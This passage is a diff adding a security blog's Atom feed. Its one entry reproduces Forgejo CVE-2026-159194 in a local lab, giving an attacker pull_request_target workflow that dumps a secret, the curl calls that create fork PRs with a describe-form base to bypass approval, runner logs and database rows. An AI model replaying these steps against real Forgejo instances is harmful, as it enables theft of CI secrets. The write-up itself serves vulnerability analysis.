@@ -1,0 +1,294 @@
+<?xml version="1.0"?>
+<feed xmlns="http://www.w3.org/2005/Atom">
+    <id>https://blog.wxl.pw</id>
+    <title>娃娃团队 • Posts by &#34;漏洞复现&#34; tag</title>
+    <link href="https://blog.wxl.pw" />
+    <updated>2026-12-24T22:05:29.000Z</updated>
+    <category term="重置" />
+    <category term="CVE-2026-159194" />
+    <category term="Forgejo" />
+    <category term="Actions" />
+    <category term="pull_request_target" />
+    <category term="漏洞复现" />
+    <category term="CVE-2026-145930" />
+    <category term="Linux内核" />
+    <category term="kTLS" />
+    <category term="page-cache" />
+    <category term="漏洞分析" />
+    <category term="CVE-2026-142621" />
+    <category term="Grafana" />
+    <category term="Go" />
+    <category term="数据竞争" />
+    <category term="Gitea" />
+    <category term="Git" />
+    <category term="TLS指纹" />
+    <category term="JA4" />
+    <category term="JA3" />
+    <category term="HTTP/2" />
+    <category term="指纹识别" />
+    <category term="n8n" />
+    <category term="Node.js" />
+    <category term="isolated-vm" />
+    <category term="OpenSSL" />
+    <category term="CVE-2026-142748" />
+    <category term="IIS" />
+    <category term="ASP.NET" />
+    <category term="RCE" />
+    <category term="nginx" />
+    <category term="TLS 1.3" />
+    <category term="CVE-2026-141128" />
+    <category term="事件驱动" />
+    <category term="CVE-2026-143945" />
+    <category term="V8" />
+    <category term="UAF" />
+    <category term="OpenWrt" />
+    <category term="uhttpd" />
+    <category term="libubox" />
+    <category term="越界写" />
+    <category term="Pendlock" />
+    <category term="免杀对抗" />
+    <category term="环境密钥" />
+    <category term="恶意代码分析" />
+    <category term="Proxmox" />
+    <category term="spiceterm" />
+    <category term="CVE-2026-157312" />
+    <category term="CVE-2026-157311" />
+    <category term="CVE-2026-157310" />
+    <category term="整数溢出" />
+    <category term="ASan" />
+    <category term="Samba" />
+    <category term="CVE-2026-125632" />
+    <category term="堆越界读" />
+    <category term="DCE/RPC" />
+    <category term="CVE-2026-143204" />
+    <category term="CVE-2026-143466" />
+    <category term="Use-After-Rebirth" />
+    <category term="系统" />
+    <category term="更新" />
+    <category term="蓝屏" />
+    <category term="声音" />
+    <category term="网络" />
+    <category term="重装" />
+    <category term="线路" />
+    <entry>
+        <id>https://blog.wxl.pw/2026/12/24/forgejo-cve-2026-159194-describe-base-prt-secrets/</id>
+        <title>Forgejo CVE-2026-159194 端到端实测：describe 形态 base 绕过 fork 审批，四版本矩阵与原始数据</title>
+        <link rel="alternate" href="https://blog.wxl.pw/2026/12/24/forgejo-cve-2026-159194-describe-base-prt-secrets/"/>
+        <content type="html">&lt;h2 id=&#34;开始&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#开始&#34;&gt;#&lt;/a&gt; 开始&lt;/h2&gt;
+&lt;p&gt;2026-12-24 01:18 UTC，NVD 上线 CVE-2026-159194：Forgejo 在创建 PR 时对 base 的校验挡不住非分支的 git revision 表达式， &lt;code&gt;pull_request_target&lt;/code&gt;  工作流会跟着这个 base 去解析 commit，CVSS 3.1 打了 9.9（CWE-843）。官方在 15.0.15 / 17.0.5 修掉，Codeberg 在 12-22 关掉全站 Forgejo Actions，并确认一名 Forgejo 贡献者用这条链打过自家组织。&lt;/p&gt;
+&lt;p&gt;公开分析（Corgea、ostorlab、rescana 等）已经把「describe 形态的 base ref → PR 的 refs/pull/*/head 被当成 base → 跑 pull_request_target 拿 secrets」讲清楚了，但没有人把端到端实测摆出来：PR 的 base 字段在库里长什么样、git 解析到哪个 commit、 &lt;code&gt;action_run&lt;/code&gt;  的  &lt;code&gt;workflow_source_commit&lt;/code&gt;  是什么、runner 日志里的  &lt;code&gt;GITHUB_REF&lt;/code&gt;  是什么、旧版 secrets 能不能真的落盘、新版到底在哪一层拦。这篇用四个本地实例（15.0.14 / 15.0.15 / 17.0.4 / 17.0.5）把这些格子填满，外加三个公开侧没写到的点：API 与 Web 的入口校验完全同源、describe 形态为什么是唯一能走通整链的形态、fork 首次贡献者的审批是怎么被零值  &lt;code&gt;NeedApproval&lt;/code&gt;  绕过去的。&lt;/p&gt;
+&lt;a id=&#34;more&#34;&gt;&lt;/a&gt;
+&lt;p&gt;:::note info 实测版本与时间&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;可打版本：Forgejo 15.0.14、17.0.4&lt;/li&gt;
+&lt;li&gt;修复版本：Forgejo 15.0.15、17.0.5&lt;/li&gt;
+&lt;li&gt;靶场：Debian 13，git 2.47.3，forgejo-runner v13.3.0（host 模式），SQLite，四个实例分别监听 127.0.0.1:3014 / 3015 / 3016 / 3017&lt;/li&gt;
+&lt;li&gt;时间线：12-25 05:56 第一个 run 成功，06:01 四版本矩阵跑完&lt;br /&gt;
+:::&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id=&#34;靶场四个实例一套-runner&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#靶场四个实例一套-runner&#34;&gt;#&lt;/a&gt; 靶场：四个实例，一套 runner&lt;/h2&gt;
+&lt;p&gt;每个版本一个独立目录、独立 SQLite、独立  &lt;code&gt;SECRET_KEY&lt;/code&gt; ， &lt;code&gt;app.ini&lt;/code&gt;  只留必要项： &lt;code&gt;OFFLINE_MODE = true&lt;/code&gt; 、 &lt;code&gt;DISABLE_SSH = true&lt;/code&gt; 、 &lt;code&gt;[actions] ENABLED = true&lt;/code&gt; 。这里踩到一个启动坑：Forgejo 不允许以 root 运行（ &lt;code&gt;Forgejo is not supposed to be run as root&lt;/code&gt; ），所以建了个普通用户  &lt;code&gt;fj&lt;/code&gt; ，实例目录、二进制、 &lt;code&gt;TMPDIR&lt;/code&gt;  全部切到它名下，否则  &lt;code&gt;initRepository&lt;/code&gt;  会在 runner 用户无权的临时目录里建目录时报 permission denied。&lt;/p&gt;
+&lt;p&gt;runner 用 v13.3.0。新版 runner 把连接写进  &lt;code&gt;config.yml&lt;/code&gt;  的  &lt;code&gt;server.connections&lt;/code&gt; ，旧的  &lt;code&gt;.runner&lt;/code&gt;  文件里如果还留着  &lt;code&gt;address&lt;/code&gt; ，daemon 会直接报  &lt;code&gt;server connection conflict&lt;/code&gt; ，两个只能留一个。注册走  &lt;code&gt;forgejo-cli actions register --scope fjadmin/fjlab&lt;/code&gt; ，再  &lt;code&gt;create-runner-file --connect&lt;/code&gt;  拿到 uuid/token，写进配置，标签  &lt;code&gt;ubuntu-latest:host&lt;/code&gt; ，host 模式下 job 直接以 runner 进程的用户执行，不用 Docker。&lt;/p&gt;
+&lt;p&gt;仓库  &lt;code&gt;fjadmin/fjlab&lt;/code&gt; （public， &lt;code&gt;auto_init&lt;/code&gt; ），两个账号： &lt;code&gt;fjadmin&lt;/code&gt; （owner）和  &lt;code&gt;attacker&lt;/code&gt; （普通用户，只能读 + fork）。仓库里放一个 secret  &lt;code&gt;FLAG&lt;/code&gt; ，值是一串测试标记。&lt;/p&gt;
+&lt;h2 id=&#34;两步-pr第一步把攻击者-commit-塞进-refspull1head&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#两步-pr第一步把攻击者-commit-塞进-refspull1head&#34;&gt;#&lt;/a&gt; 两步 PR：第一步把攻击者 commit 塞进 refs/pull/1/head&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;attacker&lt;/code&gt;  先 fork，在自己的 fork 上建分支  &lt;code&gt;pwn&lt;/code&gt; ，提交一个 commit  &lt;code&gt;C1&lt;/code&gt; （ &lt;code&gt;e090b0325c80e9400a1994c0f1ddfb1061e0cfe6&lt;/code&gt; ），只加了一个文件：&lt;/p&gt;
+&lt;figure class=&#34;highlight yaml&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;12&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;13&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;14&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;attr&#34;&gt;name:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;pwn&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;attr&#34;&gt;on:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;pull_request_target&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;attr&#34;&gt;jobs:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;leak:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;runs-on:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;ubuntu-latest&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;steps:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;      &lt;span class=&#34;bullet&#34;&gt;-&lt;/span&gt; &lt;span class=&#34;attr&#34;&gt;name:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;leak-secret&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;attr&#34;&gt;run:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;|&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;string&#34;&gt;echo&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;&amp;quot;LEAK_SECRET=[$&lt;span class=&#34;template-variable&#34;&gt;&amp;#123;&amp;#123; secrets.FLAG &amp;#125;&amp;#125;&lt;/span&gt;]&amp;quot;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;string&#34;&gt;echo&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;&amp;quot;GITHUB_SHA=$&lt;span class=&#34;template-variable&#34;&gt;&amp;#123;&amp;#123; github.sha &amp;#125;&amp;#125;&lt;/span&gt;&amp;quot;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;string&#34;&gt;echo&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;&amp;quot;GITHUB_REF=$&lt;span class=&#34;template-variable&#34;&gt;&amp;#123;&amp;#123; github.ref &amp;#125;&amp;#125;&lt;/span&gt;&amp;quot;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;string&#34;&gt;echo&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;&amp;quot;GITHUB_BASE_REF=$&lt;span class=&#34;template-variable&#34;&gt;&amp;#123;&amp;#123; github.base_ref &amp;#125;&amp;#125;&lt;/span&gt;&amp;quot;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;string&#34;&gt;echo&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;&amp;quot;GITHUB_HEAD_REF=$&lt;span class=&#34;template-variable&#34;&gt;&amp;#123;&amp;#123; github.head_ref &amp;#125;&amp;#125;&lt;/span&gt;&amp;quot;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;string&#34;&gt;echo&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;&amp;quot;$&lt;span class=&#34;template-variable&#34;&gt;&amp;#123;&amp;#123; secrets.FLAG &amp;#125;&amp;#125;&lt;/span&gt;&amp;quot;&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;&amp;gt;&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;/home/fj/loot_secret.txt&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;然后开 PR #1，base 老老实实填  &lt;code&gt;main&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;curl -s -u &lt;span class=&#34;string&#34;&gt;&amp;#x27;attacker:***&amp;#x27;&lt;/span&gt; -H &lt;span class=&#34;string&#34;&gt;&amp;#x27;Content-Type: application/json&amp;#x27;&lt;/span&gt; \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  -X POST -d &lt;span class=&#34;string&#34;&gt;&amp;#x27;&amp;#123;&amp;quot;title&amp;quot;:&amp;quot;pr1 plant commit&amp;quot;,&amp;quot;head&amp;quot;:&amp;quot;attacker:pwn&amp;quot;,&amp;quot;base&amp;quot;:&amp;quot;main&amp;quot;&amp;#125;&amp;#x27;&lt;/span&gt; \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  http://127.0.0.1:3014/api/v1/repos/fjadmin/fjlab/pulls&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# HTTP/1.1 201 Created   &amp;#123;&amp;quot;id&amp;quot;:1,&amp;quot;number&amp;quot;:1,...&amp;#125;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;PR #1 本身不产生任何  &lt;code&gt;action_run&lt;/code&gt; ——base 是  &lt;code&gt;main&lt;/code&gt; ， &lt;code&gt;main&lt;/code&gt;  上没有  &lt;code&gt;pull_request_target&lt;/code&gt;  工作流，fork 里的  &lt;code&gt;pwn.yml&lt;/code&gt;  根本不会被读到。它唯一的作用是让 base 仓库多出一条 ref：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;e51f1037056f676ca7948b49204ad7aa5260dbba refs/heads/main&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;e090b0325c80e9400a1994c0f1ddfb1061e0cfe6 refs/pull/1/head&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;C1&lt;/code&gt;  已经进了 base 仓库的对象库，挂在一个不是分支的 ref 上。&lt;/p&gt;
+&lt;p&gt;第二步，另开分支  &lt;code&gt;pwn2&lt;/code&gt; （ &lt;code&gt;C1&lt;/code&gt;  上面加一个 README 改动，head commit  &lt;code&gt;23f62008db99077be81924bbb19cf748c8b8be63&lt;/code&gt; ），PR #2 的 base 填  &lt;code&gt;main-1-g&amp;lt;C1&amp;gt;&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;curl -s -u &lt;span class=&#34;string&#34;&gt;&amp;#x27;attacker:***&amp;#x27;&lt;/span&gt; -H &lt;span class=&#34;string&#34;&gt;&amp;#x27;Content-Type: application/json&amp;#x27;&lt;/span&gt; \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  -X POST -d &lt;span class=&#34;string&#34;&gt;&amp;#x27;&amp;#123;&amp;quot;title&amp;quot;:&amp;quot;pr2 describe base&amp;quot;,&amp;quot;head&amp;quot;:&amp;quot;attacker:pwn2&amp;quot;,&amp;quot;base&amp;quot;:&amp;quot;main-1-ge090b0325c80e9400a1994c0f1ddfb1061e0cfe6&amp;quot;&amp;#125;&amp;#x27;&lt;/span&gt; \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  http://127.0.0.1:3014/api/v1/repos/fjadmin/fjlab/pulls&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# HTTP/1.1 201 Created   &amp;#123;&amp;quot;id&amp;quot;:2,&amp;quot;number&amp;quot;:2,...&amp;#125;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;15.0.14 收下了。约 2 秒后 runner 拉起任务，日志（ &lt;code&gt;action_task.log_filename&lt;/code&gt;  指向的 zstd 文件）长这样：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;Runner 61623266-... (version:v13.3.0) received task 1 of job leak, triggered by event: pull_request_target&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;workflow prepared&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;⭐ Run Main leak-secret&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;LEAK_SECRET=[***]&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GITHUB_SHA=e090b0325c80e9400a1994c0f1ddfb1061e0cfe6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GITHUB_REF=refs/heads/main-1-ge090b0325c80e9400a1994c0f1ddfb1061e0cfe6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;EVENT=pull_request_target&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;🏁  Job succeeded&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;GITHUB_SHA&lt;/code&gt;  是攻击者的  &lt;code&gt;C1&lt;/code&gt; ， &lt;code&gt;GITHUB_REF&lt;/code&gt;  是  &lt;code&gt;refs/heads/main-1-g&amp;lt;C1&amp;gt;&lt;/code&gt; —— 一个仓库里根本不存在的分支名。日志里 secret 被 runner 自动打码成  &lt;code&gt;***&lt;/code&gt; ，但 job 以 root 跑，落盘文件读出来就是 secret 原值（此处不贴）。后面换一个 commit 再来一轮（PR #5，base  &lt;code&gt;main-1-gffa3734...&lt;/code&gt; ），日志里还多出两行：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;GITHUB_BASE_REF=main-1-gffa3734fecf1e06fc1a1b3008af774e0e132d861&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GITHUB_HEAD_REF=pwn4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798149299221-okcdy-img-1798149299221.png?v=1&#34; alt=&#34;触发链时序&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;库里存了什么&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#库里存了什么&#34;&gt;#&lt;/a&gt; 库里存了什么&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;pull_request&lt;/code&gt;  表（id=2）：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;base_branch = main-1-ge090b0325c80e9400a1994c0f1ddfb1061e0cfe6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;head_branch = pwn2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;merge_base  = e090b0325c80e9400a1994c0f1ddfb1061e0cfe6   ← C1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;flow        = 0（Fork）&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;action_run&lt;/code&gt;  表（id=1）：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;workflow_id           = pwn.yml&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;event                 = pull_request&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;trigger_event         = pull_request_target&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;ref                   = refs/pull/2/head&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;commit_sha            = 23f62008db99077be81924bbb19cf748c8b8be63   ← PR #2 head&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;workflow_source_commit= e090b0325c80e9400a1994c0f1ddfb1061e0cfe6   ← C1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;is_fork_pull_request  = 1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;need_approval         = 0&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;approved_by           = 0&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;status                = 1（success）&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;action_run_job.workflow_payload&lt;/code&gt;  把攻击者的 workflow 原文也存下来了，503 字节，开头：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;name: pwn\n&amp;quot;on&amp;quot;: pull_request_target\njobs:\n    leak:\n        name: leak\n        runs-on: ubuntu-latest\n        steps:\n            - name: leak-secret\n              run: |\n                echo &amp;quot;LEAK_SEC...&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;event_payload&lt;/code&gt;  里  &lt;code&gt;pull_request.base.ref&lt;/code&gt;  就是那串  &lt;code&gt;main-1-g...&lt;/code&gt; ， &lt;code&gt;base.sha&lt;/code&gt;  是  &lt;code&gt;C1&lt;/code&gt; ， &lt;code&gt;head.ref&lt;/code&gt;  是  &lt;code&gt;pwn4&lt;/code&gt; 。而  &lt;code&gt;git show-ref&lt;/code&gt;  里  &lt;code&gt;refs/heads/main-1-g*&lt;/code&gt;  命中 0 条 —— 这串名字自始至终只是一个能被 git 解析的 revision 表达式，不是分支。&lt;/p&gt;
+&lt;h2 id=&#34;describe-形态为什么能过isbranchexist-被-cat-file-骗了&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#describe-形态为什么能过isbranchexist-被-cat-file-骗了&#34;&gt;#&lt;/a&gt; describe 形态为什么能过：IsBranchExist 被 cat-file 骗了&lt;/h2&gt;
+&lt;p&gt;旧版  &lt;code&gt;services/actions/notifier_helper.go&lt;/code&gt;  第 259 行只有一句：&lt;/p&gt;
+&lt;figure class=&#34;highlight go&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;baseRef := git.BranchPrefix + input.PullRequest.BaseBranch&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;baseCommit, err := gitRepo.GetCommit(baseRef)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;BaseBranch&lt;/code&gt;  是用户可控的字符串，前面拼上  &lt;code&gt;refs/heads/&lt;/code&gt;  后交给 git。旧版  &lt;code&gt;IsBranchExist&lt;/code&gt;  的实现是  &lt;code&gt;IsReferenceExist(BranchPrefix+name)&lt;/code&gt; ，底层往  &lt;code&gt;git cat-file --batch-check&lt;/code&gt;  里写一行  &lt;code&gt;refs/heads/&amp;lt;name&amp;gt;&lt;/code&gt; 。 &lt;code&gt;cat-file&lt;/code&gt;  吃的是 revision 表达式，不是精确 ref，于是：&lt;/p&gt;
